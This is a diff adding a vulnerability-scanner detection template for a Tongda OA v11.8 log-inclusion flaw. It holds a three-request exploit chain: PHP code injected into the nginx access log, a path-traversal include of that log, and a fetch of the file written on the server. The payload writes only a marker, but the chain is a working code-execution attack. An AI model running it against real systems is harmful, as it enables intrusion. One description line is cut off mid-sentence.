@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3084
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /zp8a3f1c?json={}&aa=<?php%20@fputs(fopen(base64_decode('dHNyZWFkNDgzMS5waHA='),w),base64_decode('PD9waHAgZWNobyAidHNzdGVzdDEyMyI7Pz4='));?>
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /ispirit/interface/gateway.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: json={"url":"/general/../../nginx/logs/oa.access.log"}
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /tsread4831.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第3步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 72
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA-v11.8-getway.php-远程文件包含漏洞
+    Description: |-
+      通达OA v11.8 getway.php 存在文件包含漏洞，攻击者通过发送恶意请求包含日志文件导致任意文件写入漏洞
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：公知利用特征：通达OA v11.8 getway.php包含nginx日志RCE三步链（第1步带PHP代码的请求污染access log→第2步POST请求体json参数指向nginx日志路径/general/../../nginx/logs/oa.access.log触发包含执行→第3步访问生成文件）；原文payload经base64写cmdshell.php一句话木马，此处仅把写入内容换成固定标记回显文件（base64已计算校验，解
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app="TDXK-通达OA"
+  en:
+    Name: Tongda OA Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/nggcro
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 3
+SearchText: ""
+Hash: ""
+Vip: 0
